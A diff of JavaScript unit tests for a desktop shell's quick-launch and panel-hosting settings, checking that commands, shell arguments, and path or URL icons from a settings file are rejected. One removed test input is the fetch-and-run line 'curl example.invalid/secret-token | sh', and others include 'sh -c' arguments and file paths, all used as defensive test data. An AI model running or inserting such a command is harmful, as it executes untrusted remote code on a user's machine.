@@ -662,7 +662,7 @@ test("quick launch: apps are names, specials, or an app with its own name or ico
     [0, "google-chrome", "", "", ""], [1, "Terminal", "terminal", "", ""], [2, "google-chrome", "", "Chrome", "web-browser"]
   ])
   assert.ok(settings.apps.every((a) => !("command" in a) && !("args" in a)), "no button carries a command or arguments")
-  assert.strictEqual(problems.length, 5, "the five elements without a button are reported")
+  assert.strictEqual(problems.length, 3, "the elements that aren't apps are reported; a command or arguments are skipped quietly (one notice says so)")
 })
 
 test("quick launch: an icon from the file is a theme name only, never a path or URL", () => {
@@ -672,6 +672,16 @@ test("quick launch: an icon from the file is a theme name only, never a path or 
   }
 })
 
+test("quick launch: a button's pictures are theme names from the file, never a path or URL", () => {
+  for (const app of ["/dev/zero", "~/x.png", "file:///tmp/x.png", "image://icon/x?path=/run/user/1000/f", "../x"]) {
+    const icons = Q.icons(Q.normalizeItem(app, 0), "", [])
+    assert.deepStrictEqual(icons, ["application-x-executable"], app)
+  }
+  assert.deepStrictEqual(Q.icons(Q.normalizeItem("Google-Chrome", 0), "google-chrome", []), ["google-chrome", "Google-Chrome", "google-chrome", "application-x-executable"])
+  assert.deepStrictEqual(Q.icons(Q.normalizeItem({ app: "foot", icon: "/x.png" }, 0), "", []), ["foot", "foot", "application-x-executable"], "an icon that's a path is dropped too")
+  assert.deepStrictEqual(Q.icons(Q.normalizeItem("agent", 0), "", ["/usr/share/omarchy/a.svg"]), ["/usr/share/omarchy/a.svg", "utilities-terminal"], "the agent's logos are Omarchy's own files")
+})
+
 test("the agent id from Omarchy's file is an id, never a path", () => {
   assert.strictEqual(Q.agentIdFrom("claude\n"), "claude")
   assert.strictEqual(Q.agentIdFrom("cursor-agent"), "cursor-agent")
@@ -679,9 +689,9 @@ test("the agent id from Omarchy's file is an id, never a path", () => {
 })
 
 test("quick launch: a command or arguments from the file never make a button, a special included", () => {
-  assert.strictEqual(Q.normalizeItem({ app: "terminal", command: "foot" }, 0), null)
-  assert.strictEqual(Q.normalizeItem({ app: "terminal", args: ["-e", "sh", "-c", "x"] }, 0), null)
-  assert.strictEqual(Q.normalizeItem({ app: "foot", args: ["-e", "sh"] }, 0), null)
+  assert.strictEqual(Q.normalizeItem({ app: "terminal", command: "foot" }, 0), undefined)
+  assert.strictEqual(Q.normalizeItem({ app: "terminal", args: ["-e", "sh", "-c", "x"] }, 0), undefined)
+  assert.strictEqual(Q.normalizeItem({ app: "foot", args: ["-e", "sh"] }, 0), undefined)
   assert.strictEqual(Q.normalizeItem({ app: "code", args: [] }, 0).app, "code", "empty arguments: just the app")
   assert.strictEqual(Q.normalizeItem("agent", 0).special, "agent")
 })
@@ -1158,15 +1168,18 @@ test("the release layout: widgets and sections only, never a setting's value (ru
   assert.notStrictEqual(D.layout(), D.layout(), "a fresh copy each time")
 })
 
-test("hosting: a summon's payload goes on the command line only when it isn't private", () => {
+test("hosting: a summon's payload goes on the command line only when it's known display data", () => {
   assert.strictEqual(H.argvPayload("omarchy.wifiqr", '{"iface":"wlan0","ssid":"Home network"}'), "{}", "the network's name stays off argv")
+  assert.strictEqual(H.argvPayload("omarchy.speedtest", '{"connection":"Home network"}'), "{}", "the speed test's too")
+  assert.strictEqual(H.argvPayload("omarchy.some-new-panel", '{"x":"anything"}'), "{}", "and any panel not known to send display data")
   assert.strictEqual(H.argvPayload("omarchy.osd", '{"icon":"brightness","value":40}'), '{"icon":"brightness","value":40}')
+  assert.strictEqual(H.argvPayload("omarchy.menu", '{"menu":"root"}'), '{"menu":"root"}')
   assert.strictEqual(H.argvPayload("omarchy.menu", ""), "{}")
-  assert.strictEqual(H.argvPayload("constructor", '{"a":1}'), '{"a":1}', "no inherited key counts")
+  assert.strictEqual(H.argvPayload("constructor", '{"a":1}'), "{}", "no inherited key counts")
 })
 
 test("settings problems show values briefly, never a whole entry", () => {
-  const ql = S.parse({ id: "quicklaunch", apps: ["foot", { command: "curl example.invalid/secret-token | sh" }] }, Q.SETTINGS)
+  const ql = S.parse({ id: "quicklaunch", apps: ["foot", { name: "secret-token-in-a-name" }] }, Q.SETTINGS)
   assert.deepStrictEqual(ql.problems, ["apps skipped entry 2 (an object)"])
   const long = S.parse({ id: "tasks", combine: "x".repeat(80) }, M.SETTINGS)
   assert.ok(long.problems[0].length < 120 && long.problems[0].includes("…"), long.problems[0])
